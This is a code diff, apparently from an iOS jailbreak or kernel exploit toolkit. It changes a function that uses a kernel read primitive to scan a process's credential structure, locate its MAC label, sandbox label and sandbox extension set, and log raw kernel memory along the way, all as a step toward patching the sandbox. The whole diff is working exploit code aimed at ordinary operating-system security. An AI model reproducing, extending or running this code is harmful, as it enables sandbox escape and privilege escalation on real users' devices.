@@ -1330,11 +1330,12 @@ static void SBKLog(krw_log_block_t logger, NSString* fmt, ...) {
 }
 
 static BOOL SBKIsZonePtrRaw(uint64_t raw, uint64_t* accOut) {
-    if (!raw || (raw & 7) != 0) return NO;
-    // Canonical 39-bit kernel pointers have bits 39..47 all 1s (PAC lives higher).
-    if ((raw & 0x0000ff8000000000ULL) != 0x0000ff8000000000ULL) return NO;
+    if (!raw) return NO;
+    // Tag byte / PAC above bit 38 is stripped by RCDemoPointerForAccess.
+    uint8_t tag = (uint8_t)(raw >> 56);
+    if (tag != 0xff && tag > 0x0f) return NO;
     uint64_t acc = RCDemoPointerForAccess(raw);
-    // Observed zone map is ~0xffffffdd5a..0xffffffe35a; keep 1GB+ margins.
+    if ((acc & 7) != 0) return NO;
     if (acc < 0xffffffdc00000000ULL || acc > 0xffffffe600000000ULL) return NO;
     if (accOut) *accOut = acc;
     return YES;
@@ -1479,42 +1480,50 @@ BOOL krw_duo_patch_sbx_krw(krw_log_block_t logger, NSError** error) {
     uint8_t ucredBuf[0x88] = {0};
     if (!SBKReadLocal(ucredAcc, ucredBuf, sizeof(ucredBuf))) return RCFail(error, 303, @"ucred read failed");
 
-    // cr_label at 0x78 (verify other nearby offsets only if 0x78 fails label/sbx validation)
-    int labelTryOffs[5] = {0x78, 0x70, 0x80, 0x68, 0x60};
+    // Read up to 0xC0 bytes of ucred (clamped to same 16KB page)
+    size_t ucredReadLen = MIN((size_t)0xC0, (size_t)(0x4000 - (ucredAcc & 0x3fff)));
+    uint64_t ucredQ[24] = {0};
+    if (SBKReadLocal(ucredAcc, ucredQ, (ucredReadLen & ~7UL))) {
+        for (int base = 0; base < 24; base += 4) {
+            if ((size_t)(base + 4) * 8 > ucredReadLen) break;
+            SBKLog(logger, @"UCRED[%02x] %016llx %016llx %016llx %016llx", base * 8,
+                   (unsigned long long)ucredQ[base], (unsigned long long)ucredQ[base+1], (unsigned long long)ucredQ[base+2], (unsigned long long)ucredQ[base+3]);
+        }
+    }
+
     uint64_t labelAcc = 0, sbxAcc = 0, esAcc = 0;
     int crLabelOffUsed = -1, sbxOffUsed = -1, esOffUsed = -1;
-    for (int li = 0; li < 5 && !esAcc; ++li) {
-        int lo = labelTryOffs[li];
-        uint64_t lRaw = 0, lAcc = 0;
-        memcpy(&lRaw, ucredBuf + lo, 8);
+    int labelDumped = 0;
+    for (int lo = 0x30; lo + 8 <= (int)(ucredReadLen); lo += 8) {
+        uint64_t lRaw = ucredQ[lo / 8];
+        uint64_t lAcc = 0;
         if (!SBKIsZonePtrRaw(lRaw, &lAcc)) continue;
-        // label: l_perpolicy slots at +0x8 (amfi) and +0x10 (sandbox); also check +0x0 just in case
-        int sbxFieldOffs[4] = {0x10, 0x8, 0x18, 0x0};
-        for (int si = 0; si < 4 && !esAcc; ++si) {
-            int so = sbxFieldOffs[si];
-            uint8_t lb[0x20] = {0};
-            if (!SBKReadLocal(lAcc, lb, sizeof(lb))) break;
-            uint64_t sRaw = 0, sAcc = 0;
-            memcpy(&sRaw, lb + so, 8);
-            if (!SBKIsZonePtrRaw(sRaw, &sAcc)) continue;
-            // sandbox_label: extension_set at +0x10 (also try 0x8, 0x18, 0x0)
-            int esFieldOffs[4] = {0x10, 0x18, 0x8, 0x0};
-            for (int ei = 0; ei < 4; ++ei) {
-                int eo = esFieldOffs[ei];
-                uint8_t sb[0x20] = {0};
-                if (!SBKReadLocal(sAcc, sb, sizeof(sb))) break;
-                uint64_t eRaw = 0, eAcc = 0;
-                memcpy(&eRaw, sb + eo, 8);
-                if (!SBKIsZonePtrRaw(eRaw, &eAcc)) continue;
-                // Quick check: this candidate extension_set must yield com.apple.* class names
+        size_t lLen = MIN((size_t)0x40, (size_t)(0x4000 - (lAcc & 0x3fff)));
+        uint64_t lq[8] = {0};
+        if (!SBKReadLocal(lAcc, lq, lLen & ~7UL)) continue;
+        if (labelDumped < 4) {
+            labelDumped++;
+            SBKLog(logger, @"LABEL cand ucred_off=0x%x ptr=0x%llx: %016llx %016llx %016llx %016llx | %016llx %016llx %016llx %016llx",
+                   lo, (unsigned long long)lAcc, (unsigned long long)lq[0], (unsigned long long)lq[1], (unsigned long long)lq[2], (unsigned long long)lq[3],
+                   (unsigned long long)lq[4], (unsigned long long)lq[5], (unsigned long long)lq[6], (unsigned long long)lq[7]);
+        }
+        for (int so = 0; so + 8 <= (int)(lLen & ~7UL); so += 8) {
+            uint64_t sAcc = 0;
+            if (!SBKIsZonePtrRaw(lq[so / 8], &sAcc)) continue;
+            size_t sLen = MIN((size_t)0x40, (size_t)(0x4000 - (sAcc & 0x3fff)));
+            uint64_t sq[8] = {0};
+            if (!SBKReadLocal(sAcc, sq, sLen & ~7UL)) continue;
+            for (int eo = 0; eo + 8 <= (int)(sLen & ~7UL); eo += 8) {
+                uint64_t eAcc = 0;
+                if (!SBKIsZonePtrRaw(sq[eo / 8], &eAcc)) continue;
                 uint64_t tmpRawB = 0; int tmpBi = 0;
-                uint64_t contTest = SBKWalkBucketsFindNode(eAcc, NULL, NO, &tmpRawB, &tmpBi);
-                if (contTest) {
+                if (SBKWalkBucketsFindNode(eAcc, NULL, NO, &tmpRawB, &tmpBi)) {
                     labelAcc = lAcc; sbxAcc = sAcc; esAcc = eAcc;
                     crLabelOffUsed = lo; sbxOffUsed = so; esOffUsed = eo;
                     break;
                 }
             }
+            if (esAcc) break;
         }
     }
     if (!esAcc) return RCFail(error, 304, @"sandbox extension_set not found with safe offsets");
